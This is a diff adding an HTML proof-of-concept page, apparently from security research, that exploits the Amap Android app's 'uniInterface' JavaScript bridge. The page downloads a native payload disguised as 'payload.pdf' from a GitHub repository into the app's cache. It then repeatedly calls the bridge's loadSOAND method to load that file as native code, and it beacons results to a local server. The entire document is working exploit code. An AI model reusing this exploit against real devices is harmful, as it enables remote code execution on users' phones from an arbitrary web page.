@@ -1,0 +1,56 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Amap uniInterface remote native execution</title>
+<body>Third-party origin remote native-code execution test</body>
+<script>
+var payloadUrl = 'https://raw.githubusercontent.com/pkkulczyk/amap-rce-research/master/payload.pdf';
+var payloadPaths = {
+  'http://10.0.2.2:8000': '/data/data/com.autonavi.minimap/cache/h5_files/4a33a00ec87c4ec8e514866234b8ae6b.pdf',
+  'http://www.example.com:8000': '/data/data/com.autonavi.minimap/cache/h5_files/f2336f61def9b4eddd748849ac79ae34.pdf',
+  'https://raw.githubusercontent.com': '/data/data/com.autonavi.minimap/cache/h5_files/0b80b040f32c7bd44cfdcfc0209e9f64.pdf'
+};
+var payloadPath = payloadPaths[location.origin];
+function report(name, value) {
+  var text = name + '=' + String(value);
+  document.body.appendChild(document.createElement('pre')).textContent = text;
+  (new Image()).src = 'http://10.0.2.2:8000/result?' + encodeURIComponent(text) + '&t=' + Date.now();
+}
+function loadPayload() {
+  var request = {
+    namespace:'natives', module:'cloudresource', method:'loadSOAND', type:'method',
+    url:'https://www.amap.com',
+    params:[
+      {type:'string', param:'research'},
+      {type:'string', param:payloadPath}
+    ]
+  };
+  var result = uniInterface.invokeMethod('', JSON.stringify(request));
+  report('loadSOAND', result);
+  return result;
+}
+window.addEventListener('load', function() {
+  report('origin', location.origin);
+  report('payloadUrl', payloadUrl);
+  report('payloadPath', payloadPath);
+  report('uniInterface', typeof uniInterface);
+  setTimeout(function() {
+    var anchor = document.createElement('a');
+    anchor.href = payloadUrl;
+    anchor.download = 'payload.pdf';
+    document.body.appendChild(anchor);
+    anchor.click();
+    var attempts = 0;
+    var timer = setInterval(function() {
+      attempts++;
+      try {
+        var result = loadPayload();
+        if (attempts >= 15 || (result && (result.indexOf('"code":0') >= 0 || result.indexOf('"code":1') >= 0))) {
+          clearInterval(timer);
+        }
+      } catch (e) {
+        report('error', e.stack || e);
+      }
+    }, 1000);
+  }, 1500);
+});
+</script>
